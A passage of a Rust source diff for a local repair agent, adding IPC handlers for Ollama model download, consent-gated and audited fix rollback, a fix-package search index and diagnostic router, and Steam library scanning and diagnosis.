+  let ollama = crate::llm::ollama::OllamaProvider::from_config();
+  let ollama_running = ollama.is_available().await;
+
+  // Check if the model is already pulled
+  let model_available = if ollama_running {
+    if let Ok(models) = ollama.list_models().await {
+      ollama_tag
+        .as_ref()
+        .map(|tag| {
+          let base = tag.split(':').next().unwrap_or(tag);
+          models.iter().any(|(name, _)| name.starts_with(base))
+        })
+        .unwrap_or(false)
+    } else {
+      false
+    }
+  } else {
+    false
+  };
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+        "available": model_available,
+        "model_name": model_name,
+        "ollama_tag": ollama_tag,
+        "size_mb": download_mb,
+        "ollama_running": ollama_running,
+        "tier": format!("{}", profile.tier),
+    }),
+  )
+}
+
+/// Download the tier-appropriate local LLM via Ollama.
+///
+/// This calls `ollama pull` which handles its own progress and resumption.
+/// Returns when the model is ready.
+async fn handle_download_model(id: serde_json::Value) -> JsonRpcResponse {
+  use crate::llm::LlmProvider;
+  let profile = crate::hardware::detect_profile();
+  let specs = crate::models::downloader::models_for_tier(profile.tier);
+
+  let primary = match specs.first() {
+    Some(s) => s.clone(),
+    None => {
+      return JsonRpcResponse::error(
+        id,
+        INTERNAL_ERROR,
+        "no model configured for this hardware tier",
+      );
+    }
+  };
+
+  let ollama_tag = match &primary.ollama_tag {
+    Some(tag) => tag.clone(),
+    None => {
+      return JsonRpcResponse::error(id, INTERNAL_ERROR, "no Ollama tag for this model");
+    }
+  };
+
+  info!(
+      model = %primary.name,
+      tag = %ollama_tag,
+      size_mb = primary.size_bytes / 1_048_576,
+      "starting model download via Ollama"
+  );
+
+  let ollama = crate::llm::ollama::OllamaProvider::from_config();
+
+  if !ollama.is_available().await {
+    return JsonRpcResponse::error(
+      id,
+      INTERNAL_ERROR,
+      "Ollama is not running. Install from https://ollama.com and start it first.",
+    );
+  }
+
+  match ollama.load(&ollama_tag).await {
+    Ok(()) => {
+      info!(model = %primary.name, "model download complete");
+      JsonRpcResponse::success(
+        id,
+        serde_json::json!({
+            "success": true,
+            "model_name": primary.name,
+            "ollama_tag": ollama_tag,
+        }),
+      )
+    }
+    Err(e) => {
+      warn!(model = %primary.name, error = %e, "model download failed");
+      JsonRpcResponse::error(id, INTERNAL_ERROR, format!("model download failed: {e}"))
+    }
+  }
+}
+
+/// Roll back a previously applied fix using its snapshot name.
+///
+/// The snapshot_name is the undo handle returned from a fix execution: the
+/// APFS/VSS/LVM platform ID, or `jfx-backup-<session>` for a Minecraft fix with no
+/// system snapshot. Minecraft fixes have a registered file backup
+/// (`fix::file_undo`): the system snapshot is tried first when there is one,
+/// and the file backup is the fallback, restored and cleaned exactly like
+/// automatic rollback. Other fixes use `platform::rollback_snapshot` only.
+///
+/// Security gates (docs/plans/2026-07-02-gate-rollback-fix-ipc.md, pick-list
+/// #7): a rollback is itself a bulk file overwrite — a malicious caller could
+/// use it to clobber current files with stale snapshot contents on chosen
+/// paths — so it is gated like every other mutating IPC path:
+///   - Consent: the caller must first call `request_rollback_consent` for
+///     this exact snapshot + path set. The server-minted token is consumed
+///     here (single-use) and compared constant-time; the expected value comes
+///     from server state, never from the caller.
+///   - Kill switch: an engaged emergency halt refuses the rollback UNLESS the
+///     caller passes `user_confirmed_emergency: true` — a human-in-the-loop
+///     override that still requires the fresh single-use consent token, so no
+///     unattended caller can force a rollback during a halt. (Auto/loop
+///     rollback stays inside `execute_package_gated`'s auto-rollback and is
+///     unaffected.)
+///   - Audit: every rollback that passes the gates writes a consent audit
+///     record (token hash + target snapshot) to `audit/consent.jsonl`.
+///
+/// Params: `{ "snapshot_name": str, "changed_paths"?: [str],
+///            "consent_token": str, "user_confirmed_emergency"?: bool }`
+async fn handle_rollback_fix(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let Some(home) = dirs::home_dir() else {
+    return JsonRpcResponse::error(id, INTERNAL_ERROR, "could not resolve home directory");
+  };
+  handle_rollback_fix_gated(params, id, &home.join(".justfixit")).await
+}
+
+/// The platform snapshot `rollback_fix` must try for an undo handle: the one
+/// its undo record names, else the handle itself (issue #8: a fix whose
+/// snapshot ID was already taken gets a unique `jfx-backup-...` handle, but
+/// its record still names the real snapshot).
+fn undo_snapshot_id(base_dir: &std::path::Path, handle: &str) -> String {
+  crate::fix::file_undo::lookup(base_dir, handle)
+    .and_then(|r| r.system_snapshot)
+    .unwrap_or_else(|| handle.to_string())
+}
+
+/// Gated core of `handle_rollback_fix`, with the kill-switch/audit base dir
+/// injected so tests can exercise the gates against a temp dir. The
+/// production wrapper passes `~/.justfixit` — the same base dir the other
+/// gated handlers use.
+async fn handle_rollback_fix_gated(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+  base_dir: &std::path::Path,
+) -> JsonRpcResponse {
+  let snapshot_name = match params
+    .and_then(|p| p.get("snapshot_name"))
+    .and_then(|v| v.as_str())
+  {
+    Some(name) => name.to_string(),
+    None => {
+      return JsonRpcResponse::error(id, INVALID_PARAMS, "snapshot_name is required for rollback");
+    }
+  };
+
+  let changed_paths: Vec<String> = params
+    .and_then(|p| p.get("changed_paths"))
+    .and_then(|v| v.as_array())
+    .map(|arr| {
+      arr
+        .iter()
+        .filter_map(|v| v.as_str().map(String::from))
+        .collect()
+    })
+    .unwrap_or_default();
+
+  // ── Consent gate (mirrors handle_minecraft_apply_fix / SEC-CRIT-1) ────
+  let consent_token = match params
+    .and_then(|p| p.get("consent_token"))
+    .and_then(|v| v.as_str())
+  {
+    Some(t) if !t.is_empty() => t.to_string(),
+    _ => {
+      return JsonRpcResponse::error(
+        id,
+        INVALID_PARAMS,
+        "consent_token is required for rollback_fix; call request_rollback_consent first",
+      );
+    }
+  };
+
+  // Look up and CONSUME the server-minted token bound to this exact target
+  // (snapshot + path set). The expected value comes from server state, never
+  // from the caller; removal-on-use makes replay impossible; a token minted
+  // for a different snapshot or path set is a key miss and is refused.
+  let expected_token = match AI_CONSENT_TOKENS.lock() {
+    Ok(mut map) => match map.remove(&rollback_consent_key(&snapshot_name, &changed_paths)) {
+      Some(t) => t,
+      None => {
+        warn!(
+            snapshot_name = %snapshot_name,
+            "rollback_fix: no pending consent token for this target — call request_rollback_consent first"
+        );
+        return JsonRpcResponse::error(id, INVALID_PARAMS, "invalid or expired consent token");
+      }
+    },
+    Err(e) => {
+      error!(error = %e, "consent token store lock poisoned");
+      return JsonRpcResponse::error(id, INTERNAL_ERROR, "consent token store unavailable");
+    }
+  };
+
+  {
+    use subtle::ConstantTimeEq;
+    let ok: bool = expected_token
+      .as_bytes()
+      .ct_eq(consent_token.as_bytes())
+      .into();
+    if !ok {
+      warn!("rollback_fix: consent token mismatch");
+      return JsonRpcResponse::error(id, INVALID_PARAMS, "invalid or expired consent token");
+    }
+  }
+
+  // ── Kill switch, with an explicit human emergency override ────────────
+  // Consent is already validated above; pass NotRequired into ExecutionGates
+  // so we don't re-validate with a now-consumed token (same as the Minecraft
+  // handler). `user_confirmed_emergency: true` lets a human force an undo
+  // during a halt — it is only honored together with the fresh single-use
+  // consent token consumed above.
+  let user_confirmed_emergency = params
+    .and_then(|p| p.get("user_confirmed_emergency"))
+    .and_then(|v| v.as_bool())
+    .unwrap_or(false);
+
+  let gates = crate::agent::executor::ExecutionGates::new(
+    Some(crate::safety::kill_switch::KillSwitch::new(base_dir)),
+    crate::agent::executor::ConsentGate::NotRequired,
+  );
+  let mut emergency_override_used = false;
+  match gates.check() {
+    Ok(()) => {}
+    Err(crate::agent::executor::ExecutorError::KillSwitchEngaged(reason))
+      if user_confirmed_emergency =>
+    {
+      emergency_override_used = true;
+      warn!(
+          reason = %reason,
+          snapshot_name = %snapshot_name,
+          "rollback_fix: kill switch engaged but user confirmed emergency undo — proceeding"
+      );
+    }
+    Err(e) => {
+      warn!(error = %e, "rollback_fix refused by kill-switch gate");
+      return JsonRpcResponse::error(id, INVALID_PARAMS, e.to_string());
+    }
+  }
+
+  // ── Consent audit log (audit/consent.jsonl, same mechanism as the other
+  //    gated paths) — records every rollback with its consent token hash and
+  //    target snapshot ─────────────────────────────────────────────────────
+  {
+    use sha2::{Digest, Sha256};
+    let token_hash = format!("{:x}", Sha256::digest(consent_token.as_bytes()));
+    let record = serde_json::json!({
+        "timestamp": chrono::Utc::now().to_rfc3339(),
+        "snapshot_name": snapshot_name,
+        "path_count": changed_paths.len(),
+        "consent_token_hash": token_hash,
+        "user_action": "approved",
+        "command": "rollback_fix",
+        "emergency_override": emergency_override_used,
+    });
+    let audit_dir = base_dir.join("audit");
+    let _ = std::fs::create_dir_all(&audit_dir);
+    let audit_file = audit_dir.join("consent.jsonl");
+    if let Ok(mut f) = std::fs::OpenOptions::new()
+      .create(true)
+      .append(true)
+      .open(&audit_file)
+    {
+      use std::io::Write;
+      let _ = writeln!(f, "{}", record);
+      info!(audit_file = %audit_file.display(), "rollback consent audit record written");
+    }
+  }
+
+  info!(
+      snapshot_name = %snapshot_name,
+      path_count = changed_paths.len(),
+      "initiating manual rollback"
+  );
+
+  // Minecraft fixes register a file-backup undo record (fix/file_undo.rs):
+  // try the system snapshot when there is one, then fall back to the same
+  // restore-and-clean automatic rollback uses. Anything else: snapshot only.
+  let use_system_snapshot = !crate::fix::file_undo::system_snapshots_disabled();
+  // The platform snapshot to try is the one the undo record names; it is the
+  // handle itself unless `register` had to give this fix a unique handle
+  // because another fix already used that snapshot ID (issue #8).
+  let snapshot_id = undo_snapshot_id(base_dir, &snapshot_name);
+  let undo =
+    crate::fix::file_undo::manual_undo(base_dir, &snapshot_name, use_system_snapshot, || async {
+      crate::platform::rollback_snapshot(&snapshot_id, &changed_paths)
+        .await
+        .map_err(|e| e.to_string())
+    })
+    .await;
+  match undo {
+    Ok(report) => {
+      let (method, files_restored, artifacts_removed, cleanup_failures) = match &report.method {
+        crate::fix::file_undo::UndoMethod::SystemSnapshot => {
+          ("system_snapshot", None, None, Vec::new())
+        }
+        crate::fix::file_undo::UndoMethod::FileBackup(r) => (
+          "file_backup",
+          Some(r.files_restored),
+          Some(r.artifacts_removed),
+          r.cleanup_failures.clone(),
+        ),
+      };
+      info!(snapshot_name = %snapshot_name, method, "rollback completed successfully");
+      JsonRpcResponse::success(
+        id,
+        serde_json::json!({
+            "success": true,
+            "snapshot_name": snapshot_name,
+            "method": method,
+            "files_restored": files_restored,
+            "artifacts_removed": artifacts_removed,
+            "cleanup_failures": cleanup_failures,
+            "snapshot_error": report.snapshot_error,
+            "message": "Fix has been undone. Your system was restored to the state before the fix.",
+        }),
+      )
+    }
+    Err(e) => {
+      warn!(snapshot_name = %snapshot_name, error = %e, "rollback failed");
+      JsonRpcResponse::error(id, INTERNAL_ERROR, format!("Could not undo the fix: {e}"))
+    }
+  }
+}
+
+/// Locate the directory of committed/cached JFX package manifests to index.
+///
+/// Resolution order:
+/// 1. `JUSTFIXIT_JFX_PACKAGES_DIR` env override (tests / deploy).
+/// 2. The runtime package cache (`~/.justfixit/cache/`) if it has been synced.
+/// 3. A repo-relative `fixtures/packages` directory (developer machines).
+///
+/// Returns `None` if no source directory exists, in which case the router runs
+/// without a JFX index (falls straight through to the LLM, as before).
+fn locate_jfx_packages_dir() -> Option<std::path::PathBuf> {
+  if let Ok(dir) = std::env::var("JUSTFIXIT_JFX_PACKAGES_DIR") {
+    let path = std::path::PathBuf::from(dir);
+    if path.is_dir() {
+      return Some(path);
+    }
+  }
+
+  if let Some(home) = dirs::home_dir() {
+    let cache = home.join(".justfixit").join("cache");
+    if cache.is_dir() {
+      return Some(cache);
+    }
+  }
+
+  // Developer fallback: repo fixtures relative to the crate manifest.
+  let fixtures =
+    std::path::Path::new(env!("CARGO_MANIFEST_DIR")).join("../../../../fixtures/packages");
+  if fixtures.is_dir() {
+    return Some(fixtures);
+  }
+
+  None
+}
+
+/// SRCH-03: Synchronous wrapper around `OllamaEmbedder` that blocks the
+/// current thread inside a Tokio `block_in_place` context.
+///
+/// `build_jfx_rag_provider` is called from a synchronous code path that may
+/// execute within a Tokio worker thread. `block_in_place` allows blocking
+/// without starving the runtime; `Handle::current().block_on` drives the future
+/// to completion. The embedder is only used at index-build time (startup), not
+/// on the hot query path.
+struct SyncOllamaEmbedder(justfixit_rag::OllamaEmbedder);
+
+impl justfixit_rag::Embedder for SyncOllamaEmbedder {
+  fn embed(&self, text: &str) -> justfixit_rag::Result<Vec<f32>> {
+    tokio::task::block_in_place(|| tokio::runtime::Handle::current().block_on(self.0.embed(text)))
+  }
+}
+
+/// Outcome of probing the Ollama embedder and building the JFX index.
+struct JfxIndexOutcome {
+  /// Corpus to wrap in a provider (already built index on disk; this connection
+  /// is one of two; see `build_diagnostic_router` for the second reader).
+  corpus: justfixit_rag::CorpusBuilder,
+  /// Whether the sqlite-vec tables were populated (semantic stage available).
+  vec_available: bool,
+  /// The on-disk index path, so a second corpus connection can be opened.
+  index_path: std::path::PathBuf,
+}
+
+/// SRCH-01/02/03: Build a JFX index and return an outcome describing whether
+/// the semantic stage was populated.
+///
+/// SRCH-03: Probes the Ollama embedder (nomic-embed-text) once at startup.
+/// - If reachable: builds FTS5 + sqlite-vec 768-dim vectors; returns
+///   `vec_available = true`.
+/// - If unreachable: logs a notice and falls back to FTS5-only; returns
+///   `vec_available = false`. Agent keeps working offline (T-30-04 mitigation).
+///
+/// Returns `None` on any unrecoverable failure (no packages, no home dir, index
+/// build error) so routing degrades gracefully to the LLM path.
+fn build_jfx_index_outcome() -> Option<JfxIndexOutcome> {
+  use justfixit_rag::{
+    CorpusBuilder, Embedder as _, OllamaEmbedder, build_jfx_index, build_jfx_index_with_embedder,
+  };
+
+  let packages_dir = locate_jfx_packages_dir()?;
+  let home = dirs::home_dir()?;
+  let index_dir = home.join(".justfixit");
+  if let Err(e) = std::fs::create_dir_all(&index_dir) {
+    warn!(error = %e, "could not create JFX index dir; routing without JFX index");
+    return None;
+  }
+  let index_path = index_dir.join("jfx-index.db");
+
+  // SRCH-03: probe Ollama once; fall back to FTS5-only on any error.
+  let sync_emb = SyncOllamaEmbedder(OllamaEmbedder::default_nomic());
+  let embedder_ok = sync_emb.embed("probe").is_ok();
+
+  if !embedder_ok {
+    info!(
+      "Ollama embedder unreachable; semantic search disabled, using FTS5-only (SRCH-03 graceful degradation)"
+    );
+  }
+
+  let vec_available = if embedder_ok {
+    match build_jfx_index_with_embedder(&index_path, &packages_dir, Some(&sync_emb)) {
+      Ok(count) => {
+        info!(count, index = %index_path.display(), "built JFX index (FTS5 + semantic)");
+        true
+      }
+      Err(e) => {
+        warn!(error = %e, "failed to build JFX semantic index; falling back to FTS5-only");
+        match build_jfx_index(&index_path, &packages_dir) {
+          Ok(count) => info!(count, "built JFX FTS5-only fallback index"),
+          Err(e2) => {
+            warn!(error = %e2, "failed to build JFX index; routing without it");
+            return None;
+          }
+        }
+        false
+      }
+    }
+  } else {
+    match build_jfx_index(&index_path, &packages_dir) {
+      Ok(count) => info!(count, index = %index_path.display(), "built JFX index (FTS5-only)"),
+      Err(e) => {
+        warn!(error = %e, "failed to build JFX index; routing without it");
+        return None;
+      }
+    }
+    false
+  };
+
+  let corpus = match CorpusBuilder::open(&index_path) {
+    Ok(c) => c,
+    Err(e) => {
+      warn!(error = %e, "failed to open JFX index; routing without it");
+      return None;
+    }
+  };
+
+  Some(JfxIndexOutcome {
+    corpus,
+    vec_available,
+    index_path,
+  })
+}
+
+/// SRCH-04: current CPU architecture, normalized to the labels used in
+/// package manifest `arch` sets. Matches the `current_arch()` helper in
+/// `cache/package_cache.rs` — reuses `std::env::consts::ARCH` directly.
+fn agent_arch() -> &'static str {
+  std::env::consts::ARCH
+}
+
+/// SRCH-04: current OS version as a dotted string (e.g. "13.4" on macOS 13.4).
+///
+/// Uses `sysinfo::System::os_version()` which returns the kernel/OS version on
+/// all supported platforms. Returns empty string on failure (disables os_version
+/// filtering gracefully — unconstrained packages always match).
+fn agent_os_version() -> String {
+  sysinfo::System::os_version().unwrap_or_default()
+}
+
+/// Build a `SqliteRagProvider` from a `JfxIndexOutcome`.
+///
+/// When `vec_available` is true, constructs a semantic-enabled provider via
+/// `with_embedder`; otherwise falls back to the FTS5-only `new` constructor.
+/// SRCH-04: always stamps the agent arch + OS version so the provider filters
+/// non-matching packages at query time.
+fn make_rag_provider(outcome: JfxIndexOutcome) -> crate::routing::SqliteRagProvider {
+  use crate::routing::SqliteRagProvider;
+  use justfixit_rag::OllamaEmbedder;
+
+  let provider = if outcome.vec_available {
+    let embedder = SyncOllamaEmbedder(OllamaEmbedder::default_nomic());
+    SqliteRagProvider::with_embedder(outcome.corpus, Box::new(embedder), true)
+  } else {
+    SqliteRagProvider::new(outcome.corpus)
+  };
+  // SRCH-04: stamp the agent's arch + OS version for resolution filtering.
+  provider.with_agent_platform(agent_arch(), agent_os_version())
+}
+
+/// Build a DiagnosticRouter with real backends.
+///
+/// Stage 0 (RAG): `SqliteRagProvider` over the JFX problem-signature index
+///   (SRCH-01/02/03). FTS5 + semantic hybrid when Ollama is up; FTS5-only
+///   otherwise. A confident error-code/symptom match returns BEFORE the LLM.
+/// Stage 1: `RagSymptomMatcher` — real semantic symptom matcher backed by a
+///   second reader on the same index DB (replaces old NoopMatcher, SRCH-03).
+/// Stage 2: OllamaInference — real local LLM via Ollama HTTP API
+/// Stage 3: CloudRepairApi — real cloud diagnosis via repair-api (if env configured)
+///
+/// Callers use [`shared_diagnostic_router`]; this builds a fresh one and
+/// rebuilds the on-disk JFX index.
+fn build_diagnostic_router() -> crate::routing::DiagnosticRouter {
+  use crate::routing::traits::CloudDiagnostics;
+  use crate::routing::{
+    CloudRepairApi, DiagnosticRouter, OllamaInference, RagSymptomMatcher, RoutingConfig,
+    SqliteRagProvider,
+  };
+  use justfixit_rag::{CorpusBuilder, OllamaEmbedder};
+
+  // Build the JFX index (once, on disk) and get the outcome.
+  let (stage0_rag, stage1_matcher): (
+    Option<Box<dyn crate::routing::RagProvider>>,
+    Box<dyn crate::routing::traits::SymptomMatcher>,
+  ) = match build_jfx_index_outcome() {
+    None => (
+      None,
+      Box::new(crate::routing::rag_provider::FallbackNoopMatcher),
+    ),
+    Some(outcome) => {
+      // Open a second corpus reader on the same on-disk index for Stage 1.
+      // SQLite WAL mode allows multiple concurrent readers without contention.
+      let stage1_corpus = CorpusBuilder::open(&outcome.index_path).ok();
+      let stage1_matcher: Box<dyn crate::routing::traits::SymptomMatcher> = match stage1_corpus {
+        None => Box::new(crate::routing::rag_provider::FallbackNoopMatcher),
+        Some(corpus2) => {
+          let provider2 = if outcome.vec_available {
+            let emb2 = SyncOllamaEmbedder(OllamaEmbedder::default_nomic());
+            SqliteRagProvider::with_embedder(corpus2, Box::new(emb2), true)
+          } else {
+            SqliteRagProvider::new(corpus2)
+          };
+          // SRCH-04: stamp arch + os_version on the Stage 1 provider too.
+          let provider2 = provider2.with_agent_platform(agent_arch(), agent_os_version());
+          Box::new(RagSymptomMatcher::new(
+            std::sync::Arc::new(provider2) as std::sync::Arc<dyn crate::routing::RagProvider>
+          ))
+        }
+      };
+
+      let stage0_provider: Box<dyn crate::routing::RagProvider> =
+        Box::new(make_rag_provider(outcome));
+      (Some(stage0_provider), stage1_matcher)
+    }
+  };
+
+  // Stage 2: Real local LLM via Ollama
+  let local_llm = OllamaInference::new();
+
+  // Stage 3: Cloud repair-api (if URL configured in env)
+  let cloud: Option<Box<dyn CloudDiagnostics>> =
+    CloudRepairApi::from_env().map(|api| Box::new(api) as Box<dyn CloudDiagnostics>);
+
+  let mut config = RoutingConfig::default();
+  if cloud.is_none() {
+    config.cloud_enabled = false;
+  }
+
+  DiagnosticRouter::with_rag(
+    config,
+    stage1_matcher,
+    Box::new(local_llm),
+    cloud,
+    stage0_rag,
+  )
+}
+
+/// Builds a value once per fingerprint and hands out the same instance until
+/// the fingerprint changes.
+pub struct BuildOnce<T> {
+  slot: std::sync::Mutex<Option<(String, std::sync::Arc<T>)>>,
+  builds: std::sync::atomic::AtomicUsize,
+}
+
+impl<T> BuildOnce<T> {
+  pub const fn new() -> Self {
+    Self {
+      slot: std::sync::Mutex::new(None),
+      builds: std::sync::atomic::AtomicUsize::new(0),
+    }
+  }
+
+  pub fn get_or_build(&self, fingerprint: &str, build: impl FnOnce() -> T) -> std::sync::Arc<T> {
+    let mut slot = self.slot.lock().unwrap_or_else(|e| e.into_inner());
+    if let Some((built_for, value)) = slot.as_ref() {
+      if built_for == fingerprint {
+        return std::sync::Arc::clone(value);
+      }
+    }
+    self
+      .builds
+      .fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+    let value = std::sync::Arc::new(build());
+    *slot = Some((fingerprint.to_string(), std::sync::Arc::clone(&value)));
+    value
+  }
+
+  pub fn builds(&self) -> usize {
+    self.builds.load(std::sync::atomic::Ordering::Relaxed)
+  }
+}
+
+static ROUTER: BuildOnce<crate::routing::DiagnosticRouter> = BuildOnce::new();
+
+/// When this agent last built the JFX index (RFC 3339).
+static INDEXED_AT: std::sync::Mutex<Option<String>> = std::sync::Mutex::new(None);
+
+/// Identity of the catalog the router was built from: the packages directory
+/// plus the size and mtime of `catalog.json` and the saved catalog ETag. A
+/// catalog sync changes at least one of them.
+fn catalog_fingerprint() -> String {
+  let stamp = |path: &std::path::Path| {
+    std::fs::metadata(path)
+      .ok()
+      .map(|m| {
+        let mtime = m
+          .modified()
+          .ok()
+          .and_then(|t| t.duration_since(std::time::UNIX_EPOCH).ok())
+          .map_or(0, |d| d.as_nanos());
+        format!("{}:{mtime}", m.len())
+      })
+      .unwrap_or_else(|| "absent".to_string())
+  };
+  let packages_dir = locate_jfx_packages_dir();
+  let cache_dir = dirs::home_dir().map(|h| h.join(".justfixit").join("cache"));
+  let (catalog, etag) = match &cache_dir {
+    Some(dir) => (
+      stamp(&dir.join("catalog.json")),
+      std::fs::read_to_string(dir.join("catalog.etag")).unwrap_or_default(),
+    ),
+    None => ("absent".to_string(), String::new()),
+  };
+  format!(
+    "{}|{catalog}|{}",
+    packages_dir
+      .map(|p| p.display().to_string())
+      .unwrap_or_default(),
+    etag.trim()
+  )
+}
+
+/// The production router, built (with its JFX index) once and rebuilt only
+/// when the catalog changes — not per IPC call.
+pub(crate) fn shared_diagnostic_router() -> std::sync::Arc<crate::routing::DiagnosticRouter> {
+  ROUTER.get_or_build(&catalog_fingerprint(), || {
+    let router = build_diagnostic_router();
+    if let Ok(mut at) = INDEXED_AT.lock() {
+      *at = Some(chrono::Utc::now().to_rfc3339());
+    }
+    info!(
+      builds = ROUTER.builds(),
+      "diagnostic router and JFX index built"
+    );
+    router
+  })
+}
+
+/// What the agent knows: catalog and index state, loaded diagnostic packages,
+/// and the last scan's log classification.
+pub fn knowledge_status() -> serde_json::Value {
+  knowledge_status_in(dirs::home_dir().map(|h| h.join(".justfixit")).as_deref())
+}
+
+/// [`knowledge_status`] for an explicit agent data dir.
+pub fn knowledge_status_in(base_dir: Option<&std::path::Path>) -> serde_json::Value {
+  use crate::scanner::jfx_scanner;
+
+  let cache = base_dir.and_then(|dir| crate::cache::PackageCache::new(dir).ok());
+  let cached_packages = cache
+    .as_ref()
+    .and_then(|c| c.list_cached().ok())
+    .map_or(0, |list| list.len());
+  let catalog_version = cache
+    .as_ref()
+    .map(|c| c.catalog())
+    .filter(|catalog| !catalog.packages.is_empty())
+    .map(|catalog| catalog.updated_at.clone());
+
+  let index_path = base_dir.map(|dir| dir.join("jfx-index.db"));
+  let index_rows = index_path
+    .as_deref()
+    .filter(|p| p.is_file())
+    .and_then(|p| justfixit_rag::CorpusBuilder::open(p).ok())
+    .and_then(|corpus| corpus.corpus_stats().ok())
+    .map_or(0, |stats| stats.signatures);
+  let indexed_at = INDEXED_AT
+    .lock()
+    .ok()
+    .and_then(|at| at.clone())
+    .or_else(|| {
+      let modified = std::fs::metadata(index_path.as_deref()?)
+        .ok()?
+        .modified()
+        .ok()?;
+      Some(chrono::DateTime::<chrono::Utc>::from(modified).to_rfc3339())
+    });
+
+  let diagnostics: Vec<serde_json::Value> =
+    jfx_scanner::all_packages(&jfx_scanner::diagnostics_dir())
+      .iter()
+      .map(|pkg| {
+        serde_json::json!({
+            "id": pkg.id,
+            "title": jfx_scanner::display_title(pkg),
+            "source": pkg.origin.as_str(),
+            "signed": pkg.origin == jfx_scanner::PackageOrigin::Disk,
+            "kind": if jfx_scanner::is_log_package(pkg) { "log" } else { "standard" },
+            "severity": pkg.severity.level,
+        })
+      })
+      .collect();
+
+  serde_json::json!({
+      "agent_version": env!("CARGO_PKG_VERSION"),
+      "catalog": {
+          "version": catalog_version,
+          "cached_packages": cached_packages,
+          "index_rows": index_rows,
+          "indexed_at": indexed_at,
+      },
+      "diagnostics": diagnostics,
+      "disk_diagnostics_enabled": jfx_scanner::disk_diagnostics_enabled(),
+      "last_scan": crate::scanner::engine::last_scan(),
+  })
+}
+
+/// One line at boot saying what this agent loaded.
+pub(crate) fn log_boot_summary() {
+  let status = knowledge_status();
+  let diagnostics = status["diagnostics"]
+    .as_array()
+    .cloned()
+    .unwrap_or_default();
+  let count = |source: &str| diagnostics.iter().filter(|d| d["source"] == source).count();
+  let disk_enabled = status["disk_diagnostics_enabled"] == true;
+  info!(
+    agent_version = env!("CARGO_PKG_VERSION"),
+    catalog_version = status["catalog"]["version"].as_str().unwrap_or("none"),
+    cached_packages = status["catalog"]["cached_packages"].as_u64().unwrap_or(0),
+    index_rows = status["catalog"]["index_rows"].as_u64().unwrap_or(0),
+    diagnostics_builtin = count("builtin"),
+    diagnostics_disk = count("disk"),
+    disk_diagnostics = if disk_enabled {
+      "signature-verified"
+    } else {
+      "disabled (no signing key)"
+    },
+    "boot summary"
+  );
+}
+
+async fn handle_knowledge_status(id: serde_json::Value) -> JsonRpcResponse {
+  match tokio::task::spawn_blocking(knowledge_status).await {
+    Ok(status) => JsonRpcResponse::success(id, status),
+    Err(e) => JsonRpcResponse::error(id, INTERNAL_ERROR, format!("knowledge status failed: {e}")),
+  }
+}
+
+/// Validate a name (app name, service name, process name) against a strict
+/// allowlist pattern: alphanumeric, dots, hyphens, underscores, spaces only.
+/// Rejects any shell metacharacters that could enable injection.
+///
+/// Retained as a hardening utility + regression guard (see test) even though
+/// the legacy `execute_fix` helpers that used it were removed in FIX-H.
+#[allow(dead_code)]
+fn validate_name(name: &str) -> Result<(), String> {
+  if name.is_empty() {
+    return Err("name is empty".into());
+  }
+  if name.len() > 256 {
+    return Err("name exceeds 256 characters".into());
+  }
+  for ch in name.chars() {
+    if !(ch.is_alphanumeric() || ch == '.' || ch == '-' || ch == '_' || ch == ' ') {
+      return Err(format!("name contains forbidden character: '{ch}'"));
+    }
+  }
+  Ok(())
+}
+
+fn handle_get_history(id: serde_json::Value) -> JsonRpcResponse {
+  JsonRpcResponse::success(id, serde_json::json!([]))
+}
+
+fn handle_get_settings(id: serde_json::Value) -> JsonRpcResponse {
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+        "auto_start": false,
+        "notifications": true
+    }),
+  )
+}
+
+/// Read-only Steam library scan, ranked by the user's own playtime.
+///
+/// `top` bounds the reply because a large library would otherwise dominate an
+/// IPC message; the ranking is what makes a bound safe, since the games a user
+/// complains about are the ones they actually play.
+fn handle_steam_scan(params: Option<&serde_json::Value>, id: serde_json::Value) -> JsonRpcResponse {
+  let top = params
+    .and_then(|p| p.get("top"))
+    .and_then(serde_json::Value::as_u64)
+    .unwrap_or(50) as usize;
+
+  let install = crate::steam::scan();
+  let games: Vec<serde_json::Value> = install
+    .top_by_playtime(top)
+    .iter()
+    .map(|g| {
+      serde_json::json!({
+        "app_id": g.app_id,
+        "name": g.name,
+        "install_dir": g.install_dir,
+        "launch_options": g.launch_options,
+        "playtime_minutes": g.playtime_minutes,
+      })
+    })
+    .collect();
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+      "steam_root": install.steam_root,
+      "library_roots": install.library_roots,
+      "games_installed": install.games.len(),
+      "games": games,
+    }),
+  )
+}
+
+/// Turn a user's sentence into ranked causes, each with the fix that addresses it.
+///
+/// Accepts `symptom` as free text ("why won't my steam game start") rather than
+/// an enum, because that is what a user types. An unrecognised sentence is an
+/// explicit error listing what IS understood — guessing a symptom sends the
+/// whole diagnosis down the wrong branch, which is worse than saying "I don't
+/// know what you mean".
+fn handle_steam_diagnose(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  use crate::steam::diagnostics::{CrashEvidence, Symptom, diagnose};
+
+  let text = params
+    .and_then(|p| p.get("symptom"))
+    .and_then(serde_json::Value::as_str)
+    .unwrap_or("");
+
+  let Some(symptom) = Symptom::from_text(text) else {
+    return JsonRpcResponse::error(
+      id,
+      INVALID_PARAMS,
+      format!(
+        "could not tell what is wrong from {text:?}. Say it the way you would to a person — \
+         for example \"it won't start\", \"it crashes\", or \"I just get a black screen\"."
+      ),
+    );
+  };
+
+  let focus = params
+    .and_then(|p| p.get("app_id"))
+    .and_then(serde_json::Value::as_str);
+
+  // Crash evidence comes from the caller (the WER/event-log scanner already
+  // collects it) so this handler stays platform-neutral and testable.
+  let crashing: Vec<(String, usize)> = params
+    .and_then(|p| p.get("crashing_executables"))
+    .and_then(serde_json::Value::as_array)
+    .map(|arr| {
+      arr
+        .iter()
+        .filter_map(|e| {
+          let name = e.get("name")?.as_str()?.to_lowercase();
+          let count = e
+            .get("count")
+            .and_then(serde_json::Value::as_u64)
+            .unwrap_or(1) as usize;
+          Some((name, count))
+        })
+        .collect()
+    })
+    .unwrap_or_default();
+
+  let install = crate::steam::scan();
+  let issues = diagnose(
+    symptom,
+    &install,
+    &CrashEvidence {
+      crashing_executables: crashing,
+    },
+    focus,
+  );
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+      "symptom": format!("{symptom:?}"),
